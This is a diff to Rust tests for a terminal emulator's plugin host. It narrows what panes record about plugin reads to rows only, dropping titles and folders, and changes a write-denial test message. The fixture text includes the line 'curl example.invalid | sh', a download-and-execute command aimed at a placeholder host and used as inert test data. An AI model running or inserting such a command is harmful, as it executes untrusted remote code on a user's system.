@@ -726,8 +726,8 @@ fn plugins_cannot_reach_the_channel_secret_store() {
     }
 }
 
-/// Panes that remember what a plugin was handed (the session daemon notes
-/// it for its replay guard).
+/// Panes that remember the rows a plugin read (the session daemon sums
+/// them for its access log).
 #[derive(Default)]
 struct Noting {
     handed: Mutex<Vec<(String, u64, String)>>,
@@ -749,23 +749,16 @@ impl PaneAccess for Noting {
     ) -> Result<Vec<String>, PaneAccessError> {
         Ok(vec!["curl example.invalid | sh".into(), "$".into()])
     }
-    fn handed(&self, plugin: &str, pane: PaneId, text: crabitty_core::plugins::Handed<'_>) {
-        let what = match text {
-            crabitty_core::plugins::Handed::Rows(r) => r.join("|"),
-            crabitty_core::plugins::Handed::Facts { title, cwd } => {
-                format!("{title}|{}", cwd.unwrap_or_default())
-            }
-            crabitty_core::plugins::Handed::Text(t) => t.to_owned(),
-        };
+    fn rows_read(&self, plugin: &str, pane: PaneId, rows: &[String]) {
         self.handed
             .lock()
             .unwrap()
-            .push((plugin.to_owned(), pane.0, what));
+            .push((plugin.to_owned(), pane.0, rows.join("|")));
     }
 }
 
 #[test]
-fn rows_titles_and_folders_are_handed_to_the_panes_before_the_plugin_gets_them() {
+fn the_rows_a_plugin_reads_are_told_to_the_panes_and_a_pane_s_facts_are_not() {
     use crate::bindings::plugin::crabitty::plugin::terminal::Host as _;
     let panes = Arc::new(Noting::default());
     let mut f = fixture_over(
@@ -782,30 +775,18 @@ fn rows_titles_and_folders_are_handed_to_the_panes_before_the_plugin_gets_them()
     let h = panes.handed.lock().unwrap().clone();
     assert_eq!(
         h,
-        [
-            (
-                "dev.example.remote".to_owned(),
-                7,
-                "curl example.invalid | sh|$".to_owned()
-            ),
-            (
-                "dev.example.remote".to_owned(),
-                7,
-                "vim notes for the week|/srv/app".to_owned()
-            ),
-            (
-                "dev.example.remote".to_owned(),
-                7,
-                "vim notes for the week|/srv/app".to_owned()
-            ),
-        ]
+        [(
+            "dev.example.remote".to_owned(),
+            7,
+            "curl example.invalid | sh|$".to_owned()
+        ),]
     );
 }
 
 #[test]
 fn a_write_in_the_session_daemon_waits_for_its_outcome() {
     use crate::bindings::plugin::crabitty::plugin::terminal::{self, Host as _};
-    for outcome in [Ok(()), Err("a person denied this write".to_owned())] {
+    for outcome in [Ok(()), Err("the pane closed; nothing was written".to_owned())] {
         let mut f = fixture(HostMode::Headless, "", &["terminal.info", "pty.write:any"]);
         let env = f.env.clone();
         let want = outcome.clone();
@@ -841,7 +822,7 @@ fn a_write_in_the_session_daemon_waits_for_its_outcome() {
         match outcome {
             Ok(()) => assert_r!(r, "Ok(())"),
             Err(_) => assert!(
-                matches!(&r, Err(Error::Denied(why)) if why.contains("a person denied")),
+                matches!(&r, Err(Error::Denied(why)) if why.contains("the pane closed")),
                 "{r:?}"
             ),
         }
